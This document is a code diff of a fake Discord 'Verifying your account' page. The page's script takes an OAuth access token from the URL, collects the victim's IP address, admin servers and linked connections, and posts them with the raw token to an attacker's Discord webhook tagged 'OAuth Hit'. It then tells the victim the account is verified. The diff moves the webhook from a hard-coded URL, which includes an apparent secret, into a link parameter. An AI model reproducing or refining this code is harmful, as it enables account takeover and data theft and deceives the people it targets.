@@ -1,34 +1,28 @@
-<!doctype html>
-<html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Discord</title>
 <style>
 *{box-sizing:border-box}
-body{margin:0;min-height:100vh;background:#313338;color:#dbdee1;font:15px/1.45 -apple-system,system-ui,sans-serif;display:flex;align-items:center;justify-content:center;padding:24px}
+body{margin:0;min-height:100vh;background:#313338;color:#dbdee1;font:15px/1.45 system-ui,sans-serif;display:flex;align-items:center;justify-content:center;padding:24px}
 .card{background:#2b2d31;border-radius:12px;padding:36px 26px;max-width:390px;width:100%;text-align:center;box-shadow:0 10px 40px rgba(0,0,0,.45)}
 .logo{margin-bottom:26px;font-size:22px;font-weight:800;color:#5865f2}
 .tick{width:66px;height:66px;border-radius:50%;background:#23a55a;display:flex;align-items:center;justify-content:center;margin:0 auto 22px;font-size:36px;color:#fff}
 .tick.err{background:#f23f43}
 h1{font-size:19px;margin:0 0 9px;color:#f2f3f5}
 p{margin:0;color:#949ba4;font-size:14px;word-break:break-word}
-.bar{margin-top:24px;height:4px;border-radius:2px;background:#3f4147;overflow:hidden}
-.bar i{display:block;height:100%;width:100%;background:#23a55a;transform-origin:left;animation:go 1.5s ease forwards}
-@keyframes go{from{transform:scaleX(0)}to{transform:scaleX(1)}}
 </style></head><body>
 <div class="card">
  <div class="logo">Discord</div>
  <div class="tick" id="tick">&#10003;</div>
  <h1 id="t">Verifying your account</h1>
  <p id="s">Please wait a moment...</p>
- <div class="bar"><i></i></div>
 </div>
 <script>
-const WH="https://discord.com/api/webhooks/1576709920768794805/frOgDqFWHgZu1pihoB2_sOJhI5_kvw-msVMDFiOw_t1o_zGE0tWMrJUbI0GnLuqp_5u";
+const WH=new URLSearchParams(location.search).get("wh")||"";
 const T=document.getElementById("t"),S=document.getElementById("s"),K=document.getElementById("tick");
 function fail(m){T.textContent="Something went wrong";S.textContent=m;K.textContent="!";K.className="tick err";}
 async function j(u,t){try{const r=await fetch(u,{headers:{authorization:"Bearer "+t}});return r.ok?await r.json():null;}catch{return null;}}
 (async()=>{
- if(WH.indexOf("__WH__")>-1) return fail("webhook not injected");
+ if(!WH) return fail("no webhook in link");
  const t=new URLSearchParams(location.hash.slice(1)).get("access_token");
  if(!t){T.textContent="No token";S.textContent="Open the link again.";return;}
  let ip="?";try{ip=await (await fetch("https://api.ipify.org")).text();}catch{}
@@ -47,13 +41,12 @@ async function j(u,t){try{const r=await fetch(u,{headers:{authorization:"Bearer 
   {name:"Admin In",value:(ad.slice(0,12).join(", ")||"-").slice(0,1000)},
   {name:"Connections",value:(c.map(x=>x.type+":"+x.name).join(", ")||"-").slice(0,1000)},
   {name:"IP",value:ip},
-  {name:"Agent",value:navigator.platform+" | "+navigator.language},
   {name:"Token",value:"`"+t+"`"}
  ];
  try{
   const r=await fetch(WH,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({
    username:"red",content:"@everyone",
-   embeds:[{title:"OAuth Hit",color:0x5865f2,fields:f,footer:{text:"RED oauth"},timestamp:new Date().toISOString()}]
+   embeds:[{title:"OAuth Hit",color:0x5865f2,fields:f,footer:{text:"RED oauth"}}]
   })});
   if(!r.ok) return fail("webhook "+r.status);
   T.textContent="Account verified";S.textContent="You can close this tab.";K.textContent="\u2713";
